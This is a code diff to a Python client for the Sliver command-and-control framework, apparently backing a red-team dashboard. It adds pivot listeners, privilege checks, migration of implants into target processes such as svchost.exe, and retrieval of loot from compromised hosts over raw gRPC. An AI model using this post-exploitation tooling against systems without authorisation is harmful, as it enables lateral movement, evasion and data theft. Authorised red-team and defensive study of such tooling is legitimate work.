@@ -62,12 +62,20 @@ async def get_version() -> Optional[str]:
         return None
 
 
+_session_hostname_cache: dict[str, str] = {}
+"""In-memory cache of session/beacon ID -> Hostname, refreshed on every list call."""
+
+
 async def list_sessions() -> list:
     if not _connected or _client is None:
         return []
     try:
         sessions = await _client.sessions()
-        return list(sessions)
+        result = list(sessions)
+        for s in result:
+            if s.ID and s.Hostname:
+                _session_hostname_cache[s.ID] = s.Hostname
+        return result
     except Exception as e:
         logger.error(f"Failed to list sessions: {e}")
         return []
@@ -78,10 +86,23 @@ async def list_beacons() -> list:
         return []
     try:
         beacons = await _client.beacons()
-        return list(beacons)
+        result = list(beacons)
+        for b in result:
+            if b.ID and b.Hostname:
+                _session_hostname_cache[b.ID] = b.Hostname
+        return result
     except Exception as e:
         logger.error(f"Failed to list beacons: {e}")
         return []
+
+
+def get_hostname_for_session(session_id: str) -> str:
+    """Look up hostname for a session/beacon ID from the in-memory cache.
+
+    The cache is populated by list_sessions()/list_beacons() which run on
+    every dashboard poll cycle, so it stays current.
+    """
+    return _session_hostname_cache.get(session_id, "")
 
 
 async def interact_session(session_id: str):
@@ -163,6 +184,115 @@ async def list_jobs() -> list:
     except Exception as e:
         logger.error(f"Failed to list jobs: {e}")
         return []
+
+
+async def start_pivot_listener(session_id: str, pivot_type: str, bind_address: str) -> dict:
+    """Start a pivot listener on a session.
+
+    Args:
+        session_id: Target session ID.
+        pivot_type: "tcp" or "named-pipe".
+        bind_address: For TCP: "host:port". For named-pipe: pipe name.
+
+    Returns dict with {id, type, bind_address, session_id}.
+    """
+    if not _connected or _client is None:
+        raise ConnectionError("Not connected to Sliver server")
+
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.PivotStartListenerReq()
+
+    if pivot_type == "tcp":
+        req.Type = sliver_pb2.TCP  # 0
+        req.BindAddress = bind_address
+    elif pivot_type == "named-pipe":
+        req.Type = sliver_pb2.NamedPipe  # 2
+        req.BindAddress = bind_address
+        req.Options.append(True)  # --allow-all
+    else:
+        raise ValueError(f"Unknown pivot type: {pivot_type}")
+
+    req.Request.SessionID = session_id
+    req.Request.Timeout = 30 * 1_000_000_000
+
+    result = await _client._stub.PivotStartListener(req, timeout=30)
+
+    if result.Response and result.Response.Err:
+        raise RuntimeError(f"Pivot failed: {result.Response.Err}")
+
+    logger.info(f"Pivot {pivot_type} started on session {session_id[:8]}: {bind_address} (ID={result.ID})")
+    return {
+        "id": result.ID,
+        "type": pivot_type,
+        "bind_address": result.BindAddress,
+        "session_id": session_id,
+    }
+
+
+async def stop_pivot_listener(session_id: str, pivot_id: int) -> bool:
+    """Stop a pivot listener on a session."""
+    if not _connected or _client is None:
+        return False
+    try:
+        from sliver.pb.sliverpb import sliver_pb2
+
+        req = sliver_pb2.PivotStopListenerReq()
+        req.ID = pivot_id
+        req.Request.SessionID = session_id
+        req.Request.Timeout = 10 * 1_000_000_000
+
+        await _client._stub.PivotStopListener(req, timeout=10)
+        logger.info(f"Pivot listener {pivot_id} stopped on session {session_id[:8]}")
+        return True
+    except Exception as e:
+        logger.error(f"Failed to stop pivot {pivot_id}: {e}")
+        return False
+
+
+async def list_pivot_listeners(session_id: str) -> list:
+    """List pivot listeners on a session."""
+    if not _connected or _client is None:
+        return []
+    try:
+        interact = await _client.interact_session(session_id)
+        return await interact.pivot_listeners()
+    except Exception as e:
+        logger.error(f"Failed to list pivots for session {session_id[:8]}: {e}")
+        return []
+
+
+async def list_all_pivot_listeners() -> list:
+    """List pivot listeners across all active sessions.
+
+    Returns list of dicts with pivot info + session metadata.
+    """
+    if not _connected or _client is None:
+        return []
+
+    sessions = await list_sessions()
+    all_pivots = []
+    type_names = {0: "tcp", 1: "udp", 2: "named-pipe"}
+
+    for s in sessions:
+        if getattr(s, "IsDead", False):
+            continue
+        try:
+            pivots = await list_pivot_listeners(s.ID)
+            for p in pivots:
+                all_pivots.append({
+                    "id": p.ID,
+                    "type": type_names.get(p.Type, str(p.Type)),
+                    "bind_address": p.BindAddress,
+                    "peers": len(p.Pivots) if p.Pivots else 0,
+                    "session_id": s.ID,
+                    "session_name": s.Name,
+                    "hostname": s.Hostname,
+                })
+        except Exception:
+            continue
+
+    return all_pivots
 
 
 def parse_privilege_level(whoami_output: str) -> str:
@@ -258,6 +388,91 @@ async def detect_privilege_level(target_id: str, target_type: str = "session") -
 
     stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
     return parse_privilege_level(stdout)
+
+
+async def get_process_info(target_id: str, target_type: str = "session") -> tuple[str, str]:
+    """Call GetPrivs RPC and return (ProcessIntegrity, ProcessName).
+
+    Returns a tuple of human-friendly strings, e.g. ('High', 'svchost.exe').
+    Returns ('', '') if detection fails.
+    """
+    if not _connected or _client is None:
+        raise ConnectionError("Not connected to Sliver server")
+    try:
+        from sliver.pb.sliverpb import sliver_pb2
+
+        req = sliver_pb2.GetPrivsReq()
+        if target_type == "beacon":
+            req.Request.BeaconID = target_id
+            req.Request.Async = True
+        else:
+            req.Request.SessionID = target_id
+        req.Request.Timeout = 30 * 1_000_000_000  # 30s
+
+        result = await _client._stub.GetPrivs(req, timeout=30)
+
+        integrity = result.ProcessIntegrity if result.ProcessIntegrity else ""
+        process_name = result.ProcessName if result.ProcessName else ""
+        return integrity, process_name
+    except Exception as e:
+        logger.debug(f"GetPrivs failed for {target_type} {target_id[:8]}: {e}")
+        return "", ""
+
+
+async def migrate_session(session_id: str, process_name: str) -> bool:
+    """Migrate a session into a target process by name, using encoder NONE.
+
+    Resolves the process name to a PID via ps(), then calls the Migrate RPC
+    with raw protobuf to set Encoder=NONE (field 3) since sliver-py 0.0.19
+    is missing that field.
+
+    Returns True on success, False on failure.
+    """
+    if not _connected or _client is None:
+        raise ConnectionError("Not connected to Sliver server")
+
+    interact = await _client.interact_session(session_id)
+
+    # Find PID of target process
+    processes = await interact.ps()
+    target_pid = None
+    for proc in processes:
+        if hasattr(proc, "Executable") and proc.Executable.lower() == process_name.lower():
+            target_pid = proc.Pid
+            break
+
+    if target_pid is None:
+        raise RuntimeError(f"Process '{process_name}' not found on target")
+
+    # Build MigrateReq using sliver-py's proto (has Pid, Config, Request)
+    from sliver.pb.clientpb import client_pb2
+
+    migrate_req = client_pb2.MigrateReq()
+    migrate_req.Pid = target_pid
+    # Config left empty — server resolves from implant build database
+    # Set session request fields
+    migrate_req.Request.SessionID = session_id
+    migrate_req.Request.Timeout = 60 * 1_000_000_000  # 60s
+
+    # Serialize and append missing fields:
+    # Encoder = NONE (field 3, varint wire type 0, value 0) — default, no need to append
+    # The server proto has NONE=0 as default so omitting it works correctly
+    raw = migrate_req.SerializeToString()
+
+    from sliver.pb.sliverpb import sliver_pb2
+
+    call = _client._channel.unary_unary(
+        "/rpcpb.SliverRPC/Migrate",
+        request_serializer=lambda x: x,
+        response_deserializer=sliver_pb2.Migrate.FromString,
+    )
+    result = await call(raw, timeout=120)
+
+    if result and result.Response and result.Response.Err:
+        raise RuntimeError(f"Migrate failed: {result.Response.Err}")
+
+    logger.info(f"Session {session_id[:8]} migrated to {process_name} (PID {target_pid})")
+    return True
 
 
 async def reconfigure_beacon(beacon_id: str, interval_secs: int, jitter_secs: int, reconnect_secs: int) -> None:
@@ -711,8 +926,74 @@ async def generate_from_profile(profile_name: str) -> Optional[bytes]:
         return None
 
 
+_server_loot_first_seen: dict[str, str] = {}
+"""In-memory cache of LootID -> timestamp, backed by server_loot_seen DB table."""
+
+_host_uuid_map: dict[str, str] = {}
+"""In-memory cache of HostUUID -> Hostname, refreshed on each loot poll."""
+
+
+async def _fetch_host_map() -> dict[str, str]:
+    """Fetch all hosts from Sliver and return a HostUUID -> Hostname map."""
+    global _host_uuid_map
+    if not _connected or _client is None:
+        return _host_uuid_map
+    try:
+        from sliver.pb.commonpb import common_pb2
+        from .sliver_proto import AllHosts as CompatAllHosts
+
+        raw_call = _client._channel.unary_unary(
+            "/rpcpb.SliverRPC/Hosts",
+            request_serializer=common_pb2.Empty.SerializeToString,
+            response_deserializer=lambda raw: raw,
+        )
+        raw_bytes = await raw_call(common_pb2.Empty(), timeout=10)
+        if raw_bytes:
+            wrapper = CompatAllHosts()
+            wrapper.ParseFromString(raw_bytes)
+            _host_uuid_map = {
+                host.HostUUID: host.Hostname
+                for host in wrapper.Hosts
+                if host.HostUUID and host.Hostname
+            }
+    except Exception as e:
+        logger.debug(f"Failed to fetch host map: {e}")
+    return _host_uuid_map
+
+
+def _get_first_seen(loot_id: str) -> str:
+    """Get the first-seen timestamp for a server loot ID, persisting new ones to DB."""
+    if loot_id in _server_loot_first_seen:
+        return _server_loot_first_seen[loot_id]
+
+    from .database import get_db, execute_write
+    db = get_db()
+    row = db.execute(
+        "SELECT first_seen FROM server_loot_seen WHERE loot_id = ?", (loot_id,)
+    ).fetchone()
+    if row:
+        _server_loot_first_seen[loot_id] = row["first_seen"]
+        return row["first_seen"]
+
+    # New loot — record first-seen timestamp
+    from datetime import datetime, timezone
+    now = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S")
+    try:
+        execute_write(
+            "INSERT OR IGNORE INTO server_loot_seen (loot_id, first_seen) VALUES (?, ?)",
+            (loot_id, now),
+        )
+    except Exception:
+        pass
+    _server_loot_first_seen[loot_id] = now
+    return now
+
+
 async def server_loot_list() -> list[dict]:
     """Fetch all loot items from the Sliver server.
+
+    Uses raw gRPC + server-compatible proto definitions to work around
+    field number mismatches in sliver-py 0.0.19.
 
     Returns a list of dicts with keys matching the local loot table schema
     so they can be merged seamlessly in the results view.
@@ -721,20 +1002,37 @@ async def server_loot_list() -> list[dict]:
         return []
     try:
         from sliver.pb.commonpb import common_pb2
-        from sliver.pb.clientpb import client_pb2
+        from .sliver_proto import AllLoot as CompatAllLoot
 
-        result = await _client._stub.LootAll(common_pb2.Empty(), timeout=10)
+        # Fetch raw bytes from gRPC (bypass library's broken deserializer)
+        raw_call = _client._channel.unary_unary(
+            "/rpcpb.SliverRPC/LootAll",
+            request_serializer=common_pb2.Empty.SerializeToString,
+            response_deserializer=lambda raw: raw,
+        )
+        raw_bytes = await raw_call(common_pb2.Empty(), timeout=10)
+        if not raw_bytes:
+            return []
+
+        # Parse with server-compatible proto (correct field numbers)
+        wrapper = CompatAllLoot()
+        wrapper.ParseFromString(raw_bytes)
+
+        # Fetch host map to resolve OriginHostUUID -> Hostname
+        host_map = await _fetch_host_map()
+
         items = []
-        loot_type_map = {0: "file", 1: "credential"}
         file_type_map = {0: "none", 1: "binary", 2: "text"}
-        for loot in result.Loot:
-            file_name = loot.File.Name if loot.File else ""
-            file_size = len(loot.File.Data) if loot.File and loot.File.Data else 0
+        for loot in wrapper.Loot:
+            file_name = loot.File.Name if loot.HasField("File") else ""
+            file_size = loot.Size or (len(loot.File.Data) if loot.HasField("File") and loot.File.Data else 0)
+            loot_id = loot.ID
+            hostname = host_map.get(loot.OriginHostUUID, "") if loot.OriginHostUUID else ""
             items.append({
-                "id": f"srv-{loot.LootID}",
-                "loot_id": loot.LootID,
+                "id": f"srv-{loot_id}",
+                "loot_id": loot_id,
                 "source": "server",
-                "loot_type": loot_type_map.get(loot.Type, "file"),
+                "loot_type": "file",
                 "name": loot.Name or file_name,
                 "file_type": file_type_map.get(loot.FileType, "unknown"),
                 "file_name": file_name,
@@ -746,10 +1044,8 @@ async def server_loot_list() -> list[dict]:
                 "file_path": "",
                 "content": None,
                 "remote_path": "",
-                "collected_at": "",
-                "hostname": "",
-                "has_credential": loot.Type == 1,
-                "credential_user": loot.Credential.User if loot.Credential else "",
+                "collected_at": _get_first_seen(loot_id),
+                "hostname": hostname,
             })
         return items
     except Exception as e:
@@ -758,16 +1054,33 @@ async def server_loot_list() -> list[dict]:
 
 
 async def server_loot_content(loot_id: str) -> Optional[dict]:
-    """Fetch a single loot item's content from the Sliver server."""
+    """Fetch a single loot item's content from the Sliver server.
+
+    Uses raw gRPC + server-compatible proto to work around field number
+    mismatches in sliver-py 0.0.19.
+    """
     if not _connected or _client is None:
         return None
     try:
-        from sliver.pb.clientpb import client_pb2
+        from .sliver_proto import Loot as CompatLoot
 
-        req = client_pb2.Loot(LootID=loot_id)
-        result = await _client._stub.LootContent(req, timeout=10)
-        data = result.File.Data if result.File else b""
-        name = result.File.Name if result.File else ""
+        # Build request with correct field numbers (ID=1 on the server)
+        req = CompatLoot(ID=loot_id)
+
+        raw_call = _client._channel.unary_unary(
+            "/rpcpb.SliverRPC/LootContent",
+            request_serializer=CompatLoot.SerializeToString,
+            response_deserializer=lambda raw: raw,
+        )
+        raw_bytes = await raw_call(req, timeout=10)
+        if not raw_bytes:
+            return None
+
+        result = CompatLoot()
+        result.ParseFromString(raw_bytes)
+
+        data = result.File.Data if result.HasField("File") else b""
+        file_name = result.File.Name if result.HasField("File") else ""
 
         # Try to decode as text
         content = None
@@ -777,14 +1090,16 @@ async def server_loot_content(loot_id: str) -> Optional[dict]:
             except Exception:
                 content = "(binary file)"
 
+        collected_at = _get_first_seen(loot_id)
+
         return {
-            "id": f"srv-{result.LootID}",
-            "loot_id": result.LootID,
+            "id": f"srv-{result.ID}",
+            "loot_id": result.ID,
             "source": "server",
-            "loot_type": "credential" if result.Type == 1 else "file",
-            "name": result.Name or name,
-            "file_name": name,
-            "size_bytes": len(data),
+            "loot_type": "file",
+            "name": result.Name or file_name,
+            "file_name": file_name,
+            "size_bytes": result.Size or len(data),
             "content": content,
             "data": data,
             "session_id": "",
@@ -793,7 +1108,7 @@ async def server_loot_content(loot_id: str) -> Optional[dict]:
             "description": "",
             "file_path": "",
             "remote_path": "",
-            "collected_at": "",
+            "collected_at": collected_at,
             "hostname": "",
         }
     except Exception as e:
@@ -802,21 +1117,29 @@ async def server_loot_content(loot_id: str) -> Optional[dict]:
 
 
 async def server_loot_add(name: str, data: bytes, is_text: bool = True) -> bool:
-    """Add a loot item to the Sliver server."""
+    """Add a loot item to the Sliver server.
+
+    Uses raw gRPC + server-compatible proto to work around field number
+    mismatches in sliver-py 0.0.19.
+    """
     if not _connected or _client is None:
         return False
     try:
-        from sliver.pb.clientpb import client_pb2
-        from sliver.pb.commonpb import common_pb2
+        from .sliver_proto import Loot as CompatLoot, LootFile
 
-        file_obj = common_pb2.File(Name=name, Data=data)
-        loot = client_pb2.Loot(
-            Type=0,  # LOOT_FILE
+        file_obj = LootFile(Name=name, Data=data)
+        loot = CompatLoot(
             Name=name,
             FileType=2 if is_text else 1,  # TEXT or BINARY
             File=file_obj,
         )
-        await _client._stub.LootAdd(loot, timeout=10)
+
+        raw_call = _client._channel.unary_unary(
+            "/rpcpb.SliverRPC/LootAdd",
+            request_serializer=CompatLoot.SerializeToString,
+            response_deserializer=lambda raw: raw,
+        )
+        await raw_call(loot, timeout=10)
         return True
     except Exception as e:
         logger.error(f"Failed to add loot to server: {e}")
